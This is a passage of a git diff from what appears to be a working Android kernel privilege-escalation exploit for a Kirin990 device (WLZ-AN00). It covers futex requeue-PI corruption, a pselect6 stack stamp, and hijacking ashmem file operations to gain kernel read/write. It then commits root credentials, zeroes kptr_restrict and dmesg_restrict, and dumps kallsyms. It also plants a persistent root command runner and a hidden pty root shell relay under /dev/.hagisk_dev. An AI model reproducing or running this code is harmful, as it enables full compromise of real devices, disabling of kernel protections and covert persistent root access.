++     * pi_target.  The first requeue's EDEADLK rollback already dequeued the
++     * proxy waiter, so this release leaves owner == NULL with no waiters and
++     * does NOT wake the sleeper. */
++    atomic_store(&g_owner_release_req, 1);
++    for (int i = 0; i < 4000 && !atomic_load(&g_owner_released); i++)
++      usleep(1000);
++    pr_info("main: owner released=%d; second requeue\n",
++            atomic_load(&g_owner_released));
++    uint32_t cmp = *(volatile uint32_t *)&f_wait;
++    errno = 0;
++    long r2 = syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1,
++                      (void *)(uintptr_t)1, &f_pi_target, cmp);
++    pr_info("main: second CMP_REQUEUE_PI cmp=%u ret=%ld errno=%d\n",
++            cmp, r2, errno);
++  }
+ 
+   /* Wait for the exploit chain to finish (or fail early). */
+   for (int i = 0; i < 5000 && !atomic_load(&g_consumer_done); i++)
+@@ -530,3 +670,7 @@ int main(int argc, char **argv) {
+   }
+   return 0;
+ }
++
++
++
++
+diff --git a/src/targets/WLZ-AN00/exp64/stack.c b/src/targets/WLZ-AN00/exp64/stack.c
+index 171f322..7583f09 100644
+--- a/src/targets/WLZ-AN00/exp64/stack.c
++++ b/src/targets/WLZ-AN00/exp64/stack.c
+@@ -51,7 +51,7 @@ extern atomic_int g_stamp_failed;
+ static int g_stamp_ready;
+ 
+ /*
+- * stamp_fds_prepare — make every fd the payload can select() refer to an
++ * stamp_fds_prepare ? make every fd the payload can select() refer to an
+  * empty pipe read end with a live writer.
+  */
+ static int stamp_fds_prepare(void) {
+@@ -109,7 +109,37 @@ static int stamp_fds_prepare(void) {
+   return 1;
+ }
+ 
++static int stamp_x_off(void) {
++  static int cached = -1;
++  if (cached < 0) {
++    const char *e = getenv("EXP_WAITER_OFF");
++    cached = (e && *e) ? (int)strtol(e, NULL, 0) : PSELECT_WAITER_OFF;
++  }
++  return cached;
++}
++
++/* Place payload word k at rt_waiter+8*k.  The waiter sits X bytes into the
++ * kernel's stack_fds block; pselect6 copies rfds to block+0, wfds (out) to
++ * block+40 and efds (ex) to block+80, so payload byte 8k must be written at
++ * user offset X+8k across the three bitmaps.  Passing rfds widens the
++ * controllable window to [block, block+120), covering waiter_off < 40. */
++static void stamp_apply(unsigned char *rfds, unsigned char *wfds,
++                        unsigned char *efds, const uint64_t *buf) {
++  int x = stamp_x_off();
++  for (int k = 0; k < 9; k++) {
++    int off = x + 8 * k;
++    if (off >= 0 && off + 8 <= PSELECT_SET_BYTES) {
++      memcpy(rfds + off, buf + k, 8);
++    } else if (off >= PSELECT_SET_BYTES && off + 8 <= 2 * PSELECT_SET_BYTES) {
++      memcpy(wfds + off - PSELECT_SET_BYTES, buf + k, 8);
++    } else if (off >= 2 * PSELECT_SET_BYTES && off + 8 <= 3 * PSELECT_SET_BYTES) {
++      memcpy(efds + off - 2 * PSELECT_SET_BYTES, buf + k, 8);
++    }
++  }
++}
++
+ void do_stamp_stack(uint64_t *buf) {
++  unsigned char rfds[PSELECT_SET_BYTES];
+   unsigned char wfds[PSELECT_SET_BYTES];
+   unsigned char efds[PSELECT_SET_BYTES];
+   struct timespec ts;
+@@ -124,6 +154,7 @@ void do_stamp_stack(uint64_t *buf) {
+     return;
+   }
+ 
++  memset(rfds, 0, sizeof(rfds));
+   memset(wfds, 0, sizeof(wfds));
+   memset(efds, 0, sizeof(efds));
+ 
+@@ -131,28 +162,20 @@ void do_stamp_stack(uint64_t *buf) {
+      * word k of the payload must land on rt_waiter + 8*k.  The bitmaps are
+      * contiguous: write set covers fd_set[0x28,0x50), except set [0x50,0x78).
+      */
+-  memcpy(wfds + 8, buf + 0, 8);  /* +0x00 tree_entry.__rb_parent_color */
+-  memcpy(wfds + 16, buf + 1, 8); /* +0x08 tree_entry.rb_right          */
+-  memcpy(wfds + 24, buf + 2, 8); /* +0x10 tree_entry.rb_left = target  */
+-  memcpy(wfds + 32, buf + 3, 8); /* +0x18 pi_tree_entry.__rb_parent     */
+-  memcpy(efds + 0, buf + 4, 8);  /* +0x20 pi_tree_entry.rb_right        */
+-  memcpy(efds + 8, buf + 5, 8);  /* +0x28 pi_tree_entry.rb_left         */
+-  memcpy(efds + 16, buf + 6, 8); /* +0x30 waiter->task                  */
+-  memcpy(efds + 24, buf + 7, 8); /* +0x38 waiter->lock                  */
+-  memcpy(efds + 32, buf + 8, 8); /* +0x40 waiter->prio (must != task)   */
++  stamp_apply(rfds, wfds, efds, buf);
+ 
+   ts.tv_sec = STAMP_PARK_SEC;
+   ts.tv_nsec = 0;
+ 
+   pr_info("stamp: pselect6 nfds=%d waiter_off=%#x prio=%llu\n", PSELECT_NFDS,
+-          PSELECT_WAITER_OFF, (unsigned long long)buf[8]);
++          stamp_x_off(), (unsigned long long)buf[8]);
+ 
+   /* Let the consumer fire only after the bitmaps have been copied in. */
+   atomic_store(&g_consumer_go, 1);
+ 
+   extern atomic_int g_consumer_done;
+   for (;;) {
+-    syscall(__NR_pselect6, PSELECT_NFDS, NULL, wfds, efds, &ts, NULL);
++    syscall(__NR_pselect6, PSELECT_NFDS, rfds, wfds, efds, &ts, NULL);
+ 
+     if (atomic_load_explicit(&g_consumer_done, memory_order_acquire))
+       break;
+@@ -165,15 +188,7 @@ void do_stamp_stack(uint64_t *buf) {
+          * re-park.  This replaces the old userspace yield-spin (which pegged
+          * a core whenever pselect returned early).
+          */
+-    memcpy(wfds + 8, buf + 0, 8);
+-    memcpy(wfds + 16, buf + 1, 8);
+-    memcpy(wfds + 24, buf + 2, 8);
+-    memcpy(wfds + 32, buf + 3, 8);
+-    memcpy(efds + 0, buf + 4, 8);
+-    memcpy(efds + 8, buf + 5, 8);
+-    memcpy(efds + 16, buf + 6, 8);
+-    memcpy(efds + 24, buf + 7, 8);
+-    memcpy(efds + 32, buf + 8, 8);
++    stamp_apply(rfds, wfds, efds, buf);
+   }
+ 
+   /*
+@@ -183,3 +198,5 @@ void do_stamp_stack(uint64_t *buf) {
+      * is what overwrites ->pi_blocked_on, so it is safe by construction.
+      */
+ }
++
++
+diff --git a/src/targets/WLZ-AN00/fops.c b/src/targets/WLZ-AN00/fops.c
+index 10fa4c3..e5abbf0 100644
+--- a/src/targets/WLZ-AN00/fops.c
++++ b/src/targets/WLZ-AN00/fops.c
+@@ -1,5 +1,5 @@
+ /*
+- * fops — CFI helpers + try_cfi_stage cred/fk3/rootsvc orchestration.
++ * fops ? CFI helpers + try_cfi_stage cred/fk3/rootsvc orchestration.
+  * Layer: orchestration.
+  * Target-agnostic logic; all device-specific offsets live in target.h.
+  */
+@@ -75,7 +75,7 @@ int restore_slide_boot_id(int fd) {
+    * no-op that doubles as an "arbitrary read/write works" check. */
+   /* NB: SLIDE_*_DATA / SLIDE_SYSCTL_BOOTID are P0_DATA_ALIAS forms (linear
+    * map, phys-load based).  canon_addr() expects a *link-time image* address,
+-   * so use the *_IMAGE variants — passing the alias yields garbage like
++   * so use the *_IMAGE variants ? passing the alias yields garbage like
+    * 0xffffff973e14b880 and the read faults the kernel. */
+   uintptr_t boot_id_data = canon_addr(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE);
+   slide_bootid_want = canon_addr(SLIDE_SYSCTL_BOOTID_IMAGE);
+@@ -122,6 +122,53 @@ int restore_slide_boot_id(int fd) {
+ #endif
+ }
+ 
++/* Persistent root command runner used by ROOT_SHELL_ONLY.  The calling
++ * process already holds uid=0 (and, on the stage2 path, hvc3 permissive), so
++ * the child inherits full root credentials.  It serves commands from
++ * /data/local/tmp/root_cmd and writes stdout/stderr plus an exit status to
++ * /data/local/tmp/root_out and /data/local/tmp/root_done.  Keeping this child
++ * alive also keeps the parent's sockets (and therefore the reclaimed payload
++ * pages backing the fake policydb/cred) pinned across the supervisor exit. */
++static void root_cmd_runner(int close_fd) {
++  if (close_fd >= 0)
++    close(close_fd);
++  /* Spawn ONE long-lived shell while the exploit still holds the root
++   * credential window.  The shell only claims the command channel when its
++   * own uid is 0 AND it wins the atomic mkdir race, so a later, non-root
++   * runner can never steal commands from the root shell (that race is what
++   * made earlier attempts fall back to uid=2000 after ~2 minutes). */
++  pid_t sh = fork();
++  if (sh == 0) {
++    execl("/system/bin/sh", "sh", "-c",
++          "u=$(id -u 2>/dev/null); "
++          "if [ \"$u\" = \"0\" ]; then "
++          "  if mkdir /data/local/tmp/root_owner 2>/dev/null; then "
++          "    echo $$ > /data/local/tmp/root_owner/pid 2>/dev/null; "
++          "    u=$(id -u 2>/dev/null); "
++          "    echo \"claimed pid=$$ uid=$u\" > /data/local/tmp/root_owner/info; "
++          "    cat /proc/iomem > /data/local/tmp/dump_iomem.txt 2>&1; "
++          "    cat /proc/kallsyms > /data/local/tmp/dump_kallsyms.txt 2>&1; "
++          "    echo \"dumps done\" >> /data/local/tmp/root_owner/info; "
++          "    while true; do "
++          "      if [ -s /data/local/tmp/root_cmd ]; then "
++          "        cmd=$(cat /data/local/tmp/root_cmd 2>/dev/null); "
++          "        rm -f /data/local/tmp/root_cmd; "
++          "        sh -c \"$cmd\" > /data/local/tmp/root_out 2>&1; "
++          "        echo done > /data/local/tmp/root_done; "
++          "      fi; "
++          "      sleep 0.2; "
++          "    done; "
++          "  fi; "
++          "fi; "
++          "exit 0",
++          (char *)NULL);
++    _exit(127);
++  }
++  /* Keep the parent alive: it holds the exploit's sockets, which pin the
++   * reclaimed payload pages backing the kernel state. */
++  for (;;)
++    pause();
++}
+ static void gid0_dbg(const char *fmt, ...);
+ 
+ /* Two-phase cred_jar takeover, split across processes because the worker's
+@@ -354,6 +401,11 @@ int try_cfi_stage(void) {
+ 
+   uintptr_t misc_fops = canon_addr(ASHMEM_MISC_FOPS);
+   uint64_t pre_fops = 0;
++  /* NOTE: never lseek() the hijacked fd here.  The exp64 rb-write collateral
++   * stores the write target (ashmem_misc.fops, a .data address) into
++   * fake_fops+0x08 = .llseek, so lseek() would branch into .data and die with
++   * a CFI failure panic.  The authoritative hijack check is the configfs
++   * pre-read below. */
+   ssize_t pre_rb = configfs_read_once(fd, misc_fops, &pre_fops, sizeof(pre_fops));
+   if (pre_rb != (ssize_t)sizeof(pre_fops) || pre_fops != fake_fops) {
+     pr_warning("cfi misc_fops mismatch ret=%zd target=%016zx "
+@@ -363,7 +415,41 @@ int try_cfi_stage(void) {
+     not_hijacked = (pre_rb == 0);
+     cfi_last_step = 4;
+     cfi_last_errno = errno;
+-    goto fail;
++    if (getenv("CFI_IGNORE_PREREAD") == NULL)
++      goto fail;
++    pr_warning("cfi: CFI_IGNORE_PREREAD set, continuing to write probe\n");
++  }
++
++  /* The hijacked window is dangerous for the whole system: every other
++   * process that opens ashmem during it receives our fake f_op, and a
++   * read/write would then be interpreted as a struct configfs_buffer.
++   * Restore the global table immediately after the hijack is proven; our
++   * already-open fd keeps its private fake f_op for the kread/kwrite
++   * primitives.  This mirrors the ALN port's verify-then-restore order and
++   * shrinks the unsafe window to open + set_name + pread + set_name + pwrite. */
++  {
++    uint64_t native_fops = canon_addr(ASHMEM_FOPS);
++    pr_info("cfi step: early restore misc_fops=%016zx <- %016llx\n",
++            misc_fops, (unsigned long long)native_fops);
++    ssize_t eret = configfs_write_once(fd, misc_fops, &native_fops,
++                                       sizeof(native_fops));
++    pr_info("cfi step: early restore ret=%zd errno=%d\n", eret, errno);
++    cfi_restore_ret = eret;
++    if (eret != (ssize_t)sizeof(native_fops)) {
++      cfi_last_step = 5;
++      cfi_last_errno = errno;
++      goto fail;
++    }
++    uint64_t check = 0;
++    ssize_t crb = configfs_read_once(fd, misc_fops, &check, sizeof(check));
++    fops_before = check;
++    if (crb != (ssize_t)sizeof(check) || check != native_fops) {
++      cfi_last_step = 6;
++      cfi_last_errno = errno;
++      goto fail;
++    }
++    pr_info("cfi step: ashmem_misc.fops restored=%016llx\n",
++            (unsigned long long)check);
+   }
+ 
+   char payload[] = "CFI_FRIENDLY_CONFIGFS_BIN_WRITE_OK";
+@@ -675,7 +761,7 @@ int try_cfi_stage(void) {
+       if (svc_mode && pshm) {
+         /* Wait until the parent has installed the uid-0 cred into fobj.
+          * Forking the relay earlier makes it inherit a private copy of the
+-         * pre-patch cred (uid 65534) — that is why whoami used to report
++         * pre-patch cred (uid 65534) ? that is why whoami used to report
+          * overflowuid. */
+         while (!pshm->go) {
+           usleep(1000);
+@@ -684,6 +770,142 @@ int try_cfi_stage(void) {
+          * whatever the gid probe below does. */
+         pr_info("fk3: worker go uid=%u gid=%u, forking relay\n", getuid(), getgid());
+         fsync(1);
++        if (getenv("ROOT_SHELL_ONLY")) {
++          /* Interactive-shell mode: the worker holds uid=0 with the full
++           * capability set in the shell domain.  Fork the shared persistent
++           * runner (root-cmd channel + claim arbitration); the runner's parent
++           * pauses forever so the forked root shell keeps the reclaimed pages
++           * and root credential alive for the rest of the boot.  The worker
++           * itself exits so the risky gid0/sidtab hand-off never runs. */
++          pid_t rr = fork();
++          if (rr == 0) {
++            root_cmd_runner(fd);
++            _exit(0);
++          }
++          pr_info("fk3: root command runner pid=%d uid=%u gid=%u\n", (int)rr,
++                  getuid(), getgid());
++          fsync(1);
++          if (getenv("PTY_RELAY")) {
++            /* Opt-in: also serve the upstream relay protocol (hu abstract
++             * socket + pty root shell) from this worker.  The implementation
++             * is the same relay.c code the normal flow uses (upstream 17a11e9
++             * module split + d59c4f4 /dev/.hagisk_dev IPC); it is only entered
++             * earlier, before the gid0 hand-off, so the interactive channel
++             * survives on NOH.  The worker keeps running as the relay instead
++             * of exiting; the forked root_cmd_runner above is unaffected. */
++            setsid();
++            signal(SIGHUP, SIG_IGN);
++            signal(SIGPIPE, SIG_IGN);
++            extern const unsigned char embedded_hu_start[];
++            extern const unsigned char embedded_hu_end[];
++            size_t hu_sz = (size_t)(embedded_hu_end - embedded_hu_start);
++            int hu_ok = (hu_sz == 0);
++            for (int attempt = 0; attempt < 400 && !hu_ok; attempt++) {
++              mkdir("/dev/.hagisk_dev", 0777);
++              chmod("/dev/.hagisk_dev", 0777);
++              int hfd = open("/dev/.hagisk_dev/hu",
++                             O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0755);
++              if (hfd >= 0) {
++                size_t hoff = 0;
++                while (hoff < hu_sz) {
++                  ssize_t hw = write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
++                  if (hw <= 0)
++                    break;
++                  hoff += (size_t)hw;
++                }
++                fchmod(hfd, 0755);
++                close(hfd);
++                struct stat st;
++                if (stat("/dev/.hagisk_dev/hu", &st) == 0 &&
++                    st.st_size == (off_t)hu_sz) {
++                  hu_ok = 1;
++                }
++              }
++              if (!hu_ok)
++                usleep(100000);
++            }
++            pr_info("fk3: pty_relay hu deploy ok=%d size=%zu\n", hu_ok, hu_sz);
++            fsync(1);
++            /* Detach stdio so the relay does not hold the exploit log fd. */
++            int nd = open("/dev/null", O_RDWR);
++            if (nd >= 0) {
++              dup2(nd, 0);
++              dup2(nd, 1);
++              dup2(nd, 2);
++              if (nd > 2)
++                close(nd);
++            }
++            int srv_sock = hu_sock_init();
++            struct relay_tty rt = {-1, -1, -1, 0, 0, 0, 0, 0};
++            int rep = 0;
++            for (;;) {
++              while (waitpid(-1, NULL, WNOHANG) > 0) {
++              }
++              /* Retry the deploy + socket bind: the hvc3 permissive redirect
++               * is installed by the supervisor only after this worker forks,
++               * so the first /dev/.hagisk_dev mkdir and the abstract-socket
++               * bind can be SELinux-denied.  Both become allowed once the
++               * fake policydb is live (KEEP_PERM keeps it installed). */
++              if (!hu_ok && (++rep % 50) == 0) {
++                mkdir("/dev/.hagisk_dev", 0777);
++                chmod("/dev/.hagisk_dev", 0777);
++                int hfd = open("/dev/.hagisk_dev/hu",
++                               O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0755);
++                if (hfd >= 0) {
++                  size_t hoff = 0;
++                  while (hoff < hu_sz) {
++                    ssize_t hw = write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
++                    if (hw <= 0)
++                      break;
++                    hoff += (size_t)hw;
++                  }
++                  fchmod(hfd, 0755);
++                  close(hfd);
++                  struct stat st;
++                  if (stat("/dev/.hagisk_dev/hu", &st) == 0 &&
++                      st.st_size == (off_t)hu_sz) {
++                    hu_ok = 1;
++                    pr_info("fk3: pty_relay hu deploy retried ok\n");
++                    fsync(1);
++                  }
++                }
++              }
++              if (srv_sock < 0 && (rep % 25) == 0) {
++                srv_sock = hu_sock_init();
++                if (srv_sock >= 0) {
++                  pr_info("fk3: pty_relay socket bound late\n");
++                  fsync(1);
++                }
++              }
++              hu_sock_pump(srv_sock);
++              tty_pump(&rt);
++              usleep(20000);
++            }
++          }
++          _exit(0);
++        }
++        /* ROOT PROOF: the worker holds uid=0 in the shell domain now.  Drop a
++         * durable artifact before the gid0 probe (which can BUG the kernel):
++         * fork a child that runs /system/bin/id and writes the result to a
++         * world-readable file under /data/local/tmp. */
++        {
++          pid_t pf = fork();
++          if (pf == 0) {
++            int ofd = open("/data/local/tmp/root_proof.txt",
++                           O_WRONLY | O_CREAT | O_TRUNC, 0666);
++            if (ofd >= 0) {
++              dup2(ofd, STDOUT_FILENO);
++              dup2(ofd, STDERR_FILENO);
++              close(ofd);
++              execl("/system/bin/sh", "sh", "-c",
++                    "echo real_uid=$(id -u) real_gid=$(id -g); id; "
++                    "grep -E \"^(Uid|Gid|CapEff):\" /proc/self/status",
++                    (char *)NULL);
++              _exit(127);
++            }
++            _exit(126);
++          }
++        }
+         {
+           /* Real gid-0 root through the *legitimate* HKIP update path.
+            *
+@@ -1768,10 +1990,20 @@ int try_cfi_stage(void) {
+        * via the fake policydb's sym_val_to_name[SYM_TYPES] copy when
+        * SVC_CTX_NAME is on (see hvc3_custom_ctx). */
+       uint32_t lbs_cred = 0;
+-      configfs_read_once(fd, canon_addr(KIMAGE_TEXT_BASE + 0x2621088ULL), &lbs_cred,
+-                         sizeof(lbs_cred));
+-      if (lbs_cred > 0x28) {
+-        lbs_cred = 0;
++      /* NOH: 0x2621088 lies inside the CFI jump table (branch-instruction
++       * encodings, not data), so this historical probe always produced a
++       * value > 0x28 and was clamped to 0.  Reading it through configfs is a
++       * copy_to_user from kernel text and HARDENED_USERCOPY panics
++       * ("kernel memory exposure attempt detected from kernel text"), which
++       * is exactly what killed the device after uid=0 was reached.  Keep the
++       * effective constant without touching text; env re-enables the probe
++       * for reference builds that allow text reads. */
++      if (getenv("CFI_READ_TEXT_LBS")) {
++        configfs_read_once(fd, canon_addr(KIMAGE_TEXT_BASE + 0x2621088ULL), &lbs_cred,
++                           sizeof(lbs_cred));
++        if (lbs_cred > 0x28) {
++          lbs_cred = 0;
++        }
+       }
+       unsigned char blob[0x40];
+       memset(blob, 0, sizeof(blob));
+@@ -1921,6 +2153,84 @@ int try_cfi_stage(void) {
+                      (unsigned long long)tsec, svc_sid);
+           pshm->perm_ok = 1;
+           fsync(1);
++          if (getenv("DUMP_IOMEM")) {
++            /* Privileged dumps while the hvc3 permissive redirect is live and
++             * this process still holds the committed root credential. */
++            /* Unmask kernel pointers first: kptr_restrict sits on the same
++             * .data page as the perf sysctl, which the CFI kwrite primitive has
++             * already proven writable.  Read it back to restore afterwards. */
++            uintptr_t g_kptr = canon_addr(KIMAGE_TEXT_BASE + 0x36d3bc8ULL);
++            uintptr_t g_dmesg = canon_addr(KIMAGE_TEXT_BASE + 0x3a806a0ULL);
++            uint32_t g_zero = 0, g_kptr_old = 0, g_dmesg_old = 0;
++            configfs_read_once(fd, g_kptr, &g_kptr_old, 4);
++            configfs_read_once(fd, g_dmesg, &g_dmesg_old, 4);
++            configfs_write_once(fd, g_kptr, &g_zero, 4);
++            configfs_write_once(fd, g_dmesg, &g_zero, 4);
++            pr_info("dump unmask kptr_restrict=%u dmesg_restrict=%u\n",
++                    g_kptr_old, g_dmesg_old);
++            fsync(1);
++            const char *dsrc[2] = { "/proc/iomem", "/proc/kallsyms" };
++            const char *ddst[2] = { "/data/local/tmp/dump_iomem.txt",
++                                    "/data/local/tmp/dump_kallsyms.txt" };
++            for (int di = 0; di < 2; di++) {
++              int inp = open(dsrc[di], O_RDONLY);
++              int outp = open(ddst[di], O_WRONLY | O_CREAT | O_TRUNC, 0666);
++              long long dtot = 0;
++              if (inp >= 0 && outp >= 0) {
++                char dbuf[8192];
++                ssize_t dn;
++                while ((dn = read(inp, dbuf, sizeof(dbuf))) > 0) {
++                  ssize_t doff = 0;
++                  while (doff < dn) {
++                    ssize_t wn = write(outp, dbuf + doff, (size_t)(dn - doff));
++                    if (wn <= 0)
++                      break;
++                    doff += wn;
++                  }
++                  dtot += dn;
++                }
++              }
++              if (inp >= 0)
++                close(inp);
++              if (outp >= 0)
++                close(outp);
++              pr_info("dump %s ret=%lld errno=%d\n", dsrc[di], dtot, errno);
++            }
++            configfs_write_once(fd, g_kptr, &g_kptr_old, 4);
++            configfs_write_once(fd, g_dmesg, &g_dmesg_old, 4);
++            pr_info("dump unmask restored kptr_restrict=%u dmesg_restrict=%u\n",
++                    g_kptr_old, g_dmesg_old);
++            fsync(1);
++          }
++        }
++      }
++      if (getenv("ROOT_SHELL_ONLY")) {
++        /* Stage-2 path: this process holds uid=0 gid=0 (init mode) and the
++         * hvc3 permissive redirect is live.  Unmask kernel pointers, then fork
++         * the persistent command runner before the supervisor exits; it
++         * inherits the hijacked fd and every reclaim socket, keeping the
++         * payload pages (fake policydb, creds) pinned. */
++        uintptr_t u_kptr = canon_addr(KIMAGE_TEXT_BASE + 0x36d3bc8ULL);
++        uintptr_t u_dmesg = canon_addr(KIMAGE_TEXT_BASE + 0x3a806a0ULL);
++        uint32_t u_zero = 0;
++        configfs_write_once(fd, u_kptr, &u_zero, 4);
++        configfs_write_once(fd, u_dmesg, &u_zero, 4);
++        pr_info("rootsvc: kptr_restrict/dmesg_restrict -> 0\n");
++        fsync(1);
++        pid_t rr = fork();
++        if (rr == 0)
++          root_cmd_runner(fd);
++        pr_info("rootsvc: root command runner pid=%d uid=%u gid=%u\n", (int)rr,
++                getuid(), getgid());
++        fsync(1);
++        if (getenv("KEEP_PERM")) {
++          /* Hold this supervisor alive forever: it owns the reclaim sockets
++           * that pin the fake policydb page, so the hvc3 permissive redirect
++           * stays installed and every root shell command runs permissive. */
++          pr_success("rootsvc: KEEP_PERM holding supervisor alive\n");
++          fsync(1);
++          for (;;)
++            pause();
+         }
+       }
+       root_child_done = 1;
+@@ -2069,3 +2379,8 @@ fail:
+   SYSCHK(close(fd));
+   return 0;
+ }
++
++
++
++
++
+diff --git a/src/targets/WLZ-AN00/main.c b/src/targets/WLZ-AN00/main.c
+index aeab88e..25e5c9b 100644
+--- a/src/targets/WLZ-AN00/main.c
++++ b/src/targets/WLZ-AN00/main.c
+@@ -1,7 +1,9 @@
+ #include "common.h"
++#include <dirent.h>
++#include <fcntl.h>
+ 
+ /*
+- * s22/b0q main route — Quest3(exp64) trigger edition.
++ * s22/b0q main route ? Quest3(exp64) trigger edition.
+  *
+  * The futex choreography, stack stamp and sched_setattr trigger all run
+  * inside a disposable 32-bit child (src/exp64/, launched via api.c).
+@@ -26,31 +28,111 @@ extern int cfi_restore_failed; /* fops.c */
+ 
+ static void build_exp_buffer_fops(uint64_t *buf) {
+   memset(buf, 0, EXP_BUF_NWORDS * sizeof(uint64_t));
++  /* NOH port: allow the .data anchor to be supplied at runtime so candidate
++   * offsets can be tested without rebuilding (ASHMEM_OFF=0x3b02ac8). */
++  static uint64_t ashmem_fops_va;
++  if (!ashmem_fops_va) {
++    const char *env = getenv("ASHMEM_OFF");
++    uint64_t off = ASHMEM_MISC_FOPS_OFF;
++    if (env && *env) {
++      char *end = NULL;
++      unsigned long long v = strtoull(env, &end, 0);
++      if (end && *end == 0 && v) {
++        off = (uint64_t)v;
++      }
++    }
++    ashmem_fops_va = kaslr_base + off;
++    pr_warning("ASHMEM_OFF: target=%016llx (offset %#llx)\n",
++               (unsigned long long)ashmem_fops_va, (unsigned long long)off);
++  }
+ 
+   /* Write primitive: the chain walk's rt_mutex_dequeue(lock, waiter)
+    * (b0q rtmutex.c:663) rb_erases the stamped waiter's tree_entry:
+-   *   pc=fake_fops (RED, bit0=0 → no rebalance), rb_right=0,
+-   *   rb_left=target → one-child erase → rb_set_parent(child=target,
++   *   pc=fake_fops (RED, bit0=0 ? no rebalance), rb_right=0,
++   *   rb_left=target ? one-child erase ? rb_set_parent(child=target,
+    *   parent=fake_fops) writes *target = fake_fops | (*target & 1).
+-   *   &ashmem_fops is 8-aligned ⇒ *target = fake_fops exactly.
++   *   &ashmem_fops is 8-aligned ? *target = fake_fops exactly.
+    * Collateral: __rb_change_child stores `target` into fake_fops+0x08
+-   * (the .llseek slot) — repaired by repair_fake_fops_llseek(). */
++   * (the .llseek slot) ? repaired by repair_fake_fops_llseek(). */
+   buf[EXP_W_TREE_PC] = fake_fops;
+   buf[EXP_W_TREE_RIGHT] = 0;
+-  buf[EXP_W_TREE_LEFT] = kaslr_image_addr(ASHMEM_MISC_FOPS);
++  /* Isolation test: ISO_TARGET=1 sends the rb_erase write into our own payload
++   * page (known writable, unused range 0x800..0xfff) instead of ashmem_misc.
++   * Surviving the trigger then proves the exp64 mechanism itself works on this
++   * kernel, separating "wrong .data offset" from "wrong waiter layout". */
++  if (getenv("ISO_TARGET")) {
++    buf[EXP_W_TREE_LEFT] = (uint64_t)page_base + 0x800;
++    pr_warning("ISO_TARGET: write target forced to payload page %016llx\n",
++               (unsigned long long)((uint64_t)page_base + 0x800));
++  } else {
++    buf[EXP_W_TREE_LEFT] = ashmem_fops_va;
++  }
+ 
+   buf[EXP_W_PI_TREE_PC] = 0;
+   buf[EXP_W_PI_TREE_RIGHT] = 0;
+   buf[EXP_W_PI_TREE_LEFT] = 0;
+ 
++  /* Generic "write value at absolute .data offset" test: WRITE_OFF=<off>
++   * writes payload_base+PARENT_OFF (default 0x800) to base+WRITE_OFF. */
++  {
++    const char *woff = getenv("WRITE_OFF");
++    if (woff && *woff) {
++      uintptr_t payload_base = fake_fops - FOPS_TABLE_OFF;
++      uint64_t poff = 0x800;
++      const char *p = getenv("PARENT_OFF");
++      if (p && *p) {
++        poff = strtoull(p, NULL, 0);
++      }
++      buf[EXP_W_TREE_PC] = (uint64_t)(payload_base + poff);
++      buf[EXP_W_TREE_RIGHT] = 0;
++      buf[EXP_W_TREE_LEFT] = (uint64_t)kaslr_base + strtoull(woff, NULL, 0);
++      pr_warning("WRITE_OFF: value=%016llx -> target=%016llx\n",
++                 (unsigned long long)(payload_base + poff),
++                 (unsigned long long)((uint64_t)kaslr_base + strtoull(woff, NULL, 0)));
++    }
++  }
++
++  /* READ_PRIM: repoint a global pointer that /proc/filesystems walks
++   * (file_systems) at a fake file_system_type in our page, whose ->name is an
++   * arbitrary kernel address.  The rb_erase collateral lands at fake_fs+0x08,
++   * i.e. inside our own page, so no kernel data is damaged. */
++  if (getenv("READ_PRIM")) {
++    uintptr_t payload_base = fake_fops - FOPS_TABLE_OFF;
++    uintptr_t fake_fs = payload_base + 0x2800;
++    uint64_t fs_off = 0x3dfffb8ULL; /* file_systems (local Kirin990 kallsyms) */
++    const char *e = getenv("FILE_SYSTEMS_OFF");
++    if (e && *e) {
++      fs_off = strtoull(e, NULL, 0);
++    }
++    /* NEXT_FS_OFF: instead of the (bss) list head, overwrite the ->next field
++     * of a known .data file_system_type (e.g. sysfs_fs_type).  The list walk
++     * then reaches that type and jumps into our fake entry, whose ->name is
++     * an arbitrary kernel address.  Avoids depending on bss layout. */
++    const char *n = getenv("NEXT_FS_OFF");
++    if (n && *n) {
++      fs_off = strtoull(n, NULL, 0) + 0x38; /* &fs_type->next */
++    }
++    buf[EXP_W_TREE_PC] = (uint64_t)fake_fs;
++    buf[EXP_W_TREE_RIGHT] = 0;
++    buf[EXP_W_TREE_LEFT] = (uint64_t)kaslr_base + fs_off;
++    pr_warning("READ_PRIM fake_fs=%016llx target=%016llx\n",
++               (unsigned long long)fake_fs,
++               (unsigned long long)((uint64_t)kaslr_base + fs_off));
++  }
++
+   buf[EXP_W_TASK] = fake_task;
+-  buf[EXP_W_LOCK] = fake_lock;
++  if (getenv("EXP_LOCK_BAD")) {
++    buf[EXP_W_LOCK] = 0xdead000000000000ULL;
++    pr_warning("EXP_LOCK_BAD: waiter->lock forced to 0xdead000000000000\n");
++  } else {
++    buf[EXP_W_LOCK] = fake_lock;
++  }
+   buf[EXP_W_PI_PRIO] = 0; /* overwritten with task->prio by the walk */
+   buf[EXP_W_PI_DEADLINE] = 0;
+ 
+   pr_info("exp64 payload fake_fops=%016llx fake_lock=%016llx write_target=%016llx\n",
+           (unsigned long long)fake_fops, (unsigned long long)fake_lock,
+-          (unsigned long long)kaslr_image_addr(ASHMEM_MISC_FOPS));
++          (unsigned long long)ashmem_fops_va);
+ }
+ 
+ int doreplacefops(void) {
+@@ -117,7 +199,58 @@ void run_main_route_threads(void) {
+         stamp_stage_failed = 1;
+         atomic_store(&exploit_abort, 1);
+       }
++      if (getenv("HOLD_AFTER_WRITE")) {
++        /* Keep the payload page (and the repointed global) alive so the caller
++         * can read /proc/filesystems while the fake file_system_type is still
++         * mapped.  Do not release fake_fops_done: the CFI thread must stay
++         * parked. */
++        pr_success("HOLD_AFTER_WRITE: pid=%d holding payload page\n", getpid());
++        for (;;) {
++          sleep(3600);
++        }
++      }
+       atomic_store(&fake_fops_done, 1);
++      if (getenv("VERIFY_FOPS")) {
++        /* Proof of the .data anchor that needs no text offset: with CLEAN_FOPS
++         * the fake table is all-NULL, so a swapped ashmem_misc.fops makes
++         * lseek() report ESPIPE instead of ashmem_llseek's success. */
++        int fd = -1;
++        DIR *dh = opendir("/dev");
++        struct dirent *de;
++        if (dh) {
++          while ((de = readdir(dh))) {
++            if (strncmp(de->d_name, "ashmem", 6) != 0) {
++              continue;
++            }
++            char path[128];
